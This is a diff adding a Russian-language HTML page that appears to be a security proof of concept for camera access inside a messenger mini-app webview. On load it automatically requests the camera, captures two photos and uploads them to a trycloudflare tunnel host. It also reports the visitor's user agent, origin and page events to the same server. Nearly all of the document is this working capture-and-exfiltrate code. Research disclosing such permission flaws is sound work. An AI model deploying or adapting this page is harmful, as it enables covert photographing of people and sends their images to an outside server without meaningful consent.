@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Origin B — захват камеры и отправка фото</title>
+  <style>
+    body { font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif; padding: 16px; line-height: 1.35; }
+    h1 { font-size: 19px; margin: 0 0 12px; }
+    code { background: #f1f1f1; padding: 1px 4px; border-radius: 4px; word-break: break-all; }
+    #status { padding: 14px; border-radius: 10px; font-weight: 700; margin: 12px 0; text-align: center; }
+    #status.pending { background: #fff3cd; border: 1px solid #ffd966; }
+    #status.ok { background: #d8f5df; border: 1px solid #4caf50; color: #0b5d25; font-size: 16px; }
+    #status.err { background: #fde2e2; border: 1px solid #e57373; color: #8b0000; }
+    video, img.photo { width: 100%; max-width: 420px; background: #000; border-radius: 10px; display: block; margin: 8px 0; }
+    button { display: inline-block; padding: 11px 15px; margin: 6px 8px 6px 0; font-size: 14px; border-radius: 9px; border: 0; background: #2b6cff; color: #fff; font-weight: 600; }
+    button:disabled { opacity: .5; }
+    pre { background: #f7f7f7; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; font-size: 12px; }
+    .muted { color: #666; font-size: 13px; }
+    .row { display: flex; gap: 10px; flex-wrap: wrap; }
+    .row img.photo { width: calc(50% - 5px); max-width: 200px; }
+  </style>
+</head>
+<body>
+  <h1>Origin B — захват камеры и отправка фото</h1>
+  <p>Origin B: <code id="origin">?</code></p>
+  <p>WebViewHandler: <b id="wvh">проверка...</b> · Secure context: <b id="secure">?</b></p>
+  <div id="status" class="pending">Запрос камеры (getUserMedia, только video)...</div>
+  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({video:true}) → снимок → отправка на сервер проверки.</p>
+
+  <video id="preview" autoplay playsinline muted></video>
+  <canvas id="canvas" hidden></canvas>
+  <div class="row">
+    <img id="photo" class="photo" alt="Фото 1" hidden>
+    <img id="photo2" class="photo" alt="Фото 2" hidden>
+  </div>
+
+  <button id="retry">Сделать ещё фото</button>
+  <pre id="log"></pre>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    $('origin').textContent = location.origin;
+
+    const UPLOAD_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/upload";
+    const LOG_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/log";
+
+    function sendLog(event, data) {
+      const payload = JSON.stringify(Object.assign({ page: "B-camera", event: event, t: Date.now() }, data || {}));
+      try { console.log("[LOG]", payload); } catch (_) {}
+      try {
+        fetch(LOG_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain" },
+          body: payload,
+          keepalive: true
+        }).catch(function () {});
+      } catch (_) {}
+    }
+
+    function log(s) {
+      $('log').textContent += '[' + new Date().toLocaleTimeString() + '] ' + s + '\n';
+    }
+
+    function setStatus(kind, text) {
+      $('status').className = kind;
+      $('status').textContent = text;
+    }
+
+    function sleep(ms) {
+      return new Promise(function (resolve) { setTimeout(resolve, ms); });
+    }
+
+    function waitForVideo(video, timeoutMs) {
+      return new Promise(function (resolve, reject) {
+        const start = Date.now();
+        const timer = setInterval(function () {
+          if (video.videoWidth > 0 && video.videoHeight > 0 && video.readyState >= 2) {
+            clearInterval(timer);
+            resolve();
+          } else if (Date.now() - start > timeoutMs) {
+            clearInterval(timer);
+            reject(new Error('video frame timeout'));
+          }
+        }, 100);
+      });
+    }
+
+    let stream = null;
+    let busy = false;
+
+    function stopStream() {
+      if (stream) {
+        stream.getTracks().forEach(function (t) { try { t.stop(); } catch (_) {} });
+        stream = null;
+      }
+      $('preview').srcObject = null;
+    }
+
+    async function captureAndSend(tag) {
+      const video = $('preview');
+      const canvas = $('canvas');
+      const w = video.videoWidth;
+      const h = video.videoHeight;
+      if (!w || !h) throw new Error('no video dimensions');
+      const scale = Math.min(1, 960 / w);
+      canvas.width = Math.round(w * scale);
+      canvas.height = Math.round(h * scale);
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const blob = await new Promise(function (resolve) { canvas.toBlob(resolve, 'image/jpeg', 0.85); });
+      if (!blob) throw new Error('toBlob failed');
+      const resp = await fetch(UPLOAD_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'image/jpeg', 'X-Poc': 'camera-only-' + tag },
+        body: blob
+      });
+      const text = await resp.text();
+      let json = null;
+      try { json = JSON.parse(text); } catch (_) {}
+      sendLog('B_photo_sent', {
+        tag: tag,
+        status: resp.status,
+        response: json || text,
+        size: blob.size,
+        width: canvas.width,
+        height: canvas.height,
+        origin: location.origin,
+        hasWebViewHandler: !!window.WebViewHandler
+      });
+      return { json: json, text: text, blob: blob };
+    }
+
+    async function run() {
+      if (busy) return;
+      busy = true;
+      $('retry').disabled = true;
+      stopStream();
+      setStatus('pending', 'Запрос камеры (getUserMedia, только video)...');
+      sendLog('B_attempt', { origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error('navigator.mediaDevices.getUserMedia недоступен');
+        }
+        stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+        const video = $('preview');
+        video.srcObject = stream;
+        await video.play().catch(function () {});
+        await waitForVideo(video, 8000);
+        await sleep(700);
+        setStatus('pending', 'Камера получена. Делаю фото 1 и отправляю...');
+        const r1 = await captureAndSend('1');
+        $('photo').src = URL.createObjectURL(r1.blob);
+        $('photo').hidden = false;
+        await sleep(700);
+        setStatus('pending', 'Фото 1 отправлено. Делаю фото 2...');
+        const r2 = await captureAndSend('2');
+        $('photo2').src = URL.createObjectURL(r2.blob);
+        $('photo2').hidden = false;
+        const name1 = (r1.json && r1.json.name) || '?';
+        const name2 = (r2.json && r2.json.name) || '?';
+        setStatus('ok', 'CAMERA GRANTED. PHOTO SENT: ' + name1 + ', ' + name2);
+        log('PHOTO SENT: ' + name1 + ', ' + name2);
+        sendLog('B_done', { names: [name1, name2], origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+        stopStream();
+      } catch (e) {
+        const name = (e && e.name) || 'Error';
+        const msg = (e && e.message) || String(e);
+        setStatus('err', 'FAILED: ' + name + ': ' + msg);
+        log('FAILED: ' + name + ': ' + msg);
+        sendLog('B_error', { name: name, message: msg, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+      } finally {
+        busy = false;
+        $('retry').disabled = false;
+      }
+    }
+
+    $('retry').onclick = function () { run(); };
+
+    const isSecure = window.isSecureContext;
+    $('secure').textContent = isSecure ? 'да' : 'НЕТ';
+    $('wvh').textContent = window.WebViewHandler ? 'есть' : 'НЕТ';
+    $('wvh').className = window.WebViewHandler ? 'ok' : 'err';
+
+    sendLog('B_load', {
+      origin: location.origin,
+      isSecureContext: isSecure,
+      hasGetUserMedia: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
+      hasWebViewHandler: !!window.WebViewHandler,
+      userAgent: navigator.userAgent
+    });
+
+    // Автоматически запрашиваем ТОЛЬКО камеру и отправляем фото.
+    run();
+  </script>
+</body>
+</html>
